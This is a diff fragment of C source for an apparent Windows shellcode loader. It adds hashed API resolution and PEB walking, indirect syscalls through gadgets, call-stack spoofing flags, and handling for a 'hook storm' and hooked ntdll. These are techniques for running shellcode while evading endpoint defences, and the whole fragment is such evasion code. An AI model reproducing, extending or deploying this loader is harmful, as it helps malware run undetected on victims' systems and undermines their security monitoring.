+    MY_PEB* peb;
+    g_hNtdll    = get_module_by_hash(HashName(NAME_NTDLL));
+    g_hKernel32 = get_module_by_hash(HashName(NAME_KERNEL32));
+    {
+        ptr fn = g_hKernel32 ? resolve_function(g_hKernel32, HashName(NAME_STDHANDLE)) : 0;
+        if (fn) { typedef ptr (*fn_gsh)(DWORD); g_StdErr = ((fn_gsh)fn)((DWORD)-12); }
+    }
+    peb = (MY_PEB*)get_peb();
+    if (!g_StdErr && peb && peb->ProcessParameters)
+        g_StdErr = *(ptr*)((u8*)peb->ProcessParameters + 0x30);
+    t = g_hNtdll ? resolve_function(g_hNtdll, HashName(NAME_NT_WRITEFILE)) : 0;
+    if (t) resolve_stub_ex(t, &g_SsnWriteFile, &g_GadgetWriteFile);
+    g_LogOn = 1;
+}
+
 void LoaderMain(void) {
     int result = LOADER_OK;
     g_hNtdll    = get_module_by_hash(HashName(NAME_NTDLL));
     g_hKernel32 = get_module_by_hash(HashName(NAME_KERNEL32));
+    InitLog();
 
     IgnoreCtrlC();
 
     if (CommandLineHas("--no-spoof")) g_NoSpoof = 1;
+    if (CommandLineHas("--gate-stub")) g_UseStubGate = 1;
+    if (CommandLineHas("--no-probe")) g_NoProbe = 1;
+    if (CommandLineHas("--hook-storm")) g_HookStorm = 1;
+    if (CommandLineHas("--gate-report")) g_GateReport = 1;
+    if (CommandLineHas("--storm-only")) g_StormOnly = 1;
+    if (CommandLineHas("--ret")) g_RetPayload = 1;
     if (CommandLineHas("--no-patch")) g_NoPatch = 1;
     if (CommandLineHas("--quiet")) { g_NoPatch = 1; g_Quiet = 1; }
 
@@ -1478,17 +1894,13 @@ void LoaderMain(void) {
 done:
     TRACE("exit code %d", result);
 #ifdef LOADER_NO_CRT
-    {
-        ptr fn = g_hNtdll ? resolve_function(g_hNtdll, HashName(NAME_NT_TERM)) : 0;
-        if (fn) {
-            DWORD ssn = 0; ptr gadget = 0;
-            if (resolve_stub_ex(fn, &ssn, &gadget)) {
-                /* g_RetGadget was zeroed in ExecuteShellcode cleanup; force the
-                 * plain-call path so DoSyscall6 does not use it as a spoof address. */
-                g_NoSpoof = 1;
-                DoSyscall6(ssn, gadget, (ULONG64)(usize)-1, (ULONG64)(u32)result, 0, 0, 0, 0);
-            }
-        }
+    if (g_GadgetTerm) {
+        /* Already resolved before any hook storm; re-reading the stub here
+         * would fail on a hooked ntdll.  g_RetGadget was zeroed in cleanup,
+         * so force the plain-call path. */
+        g_NoSpoof = 1;
+        DoSyscall6(g_SsnTerm, g_GadgetTerm,
+                   (ULONG64)(usize)-1, (ULONG64)(u32)result, 0, 0, 0, 0);
     }
     __builtin_trap();
 #else
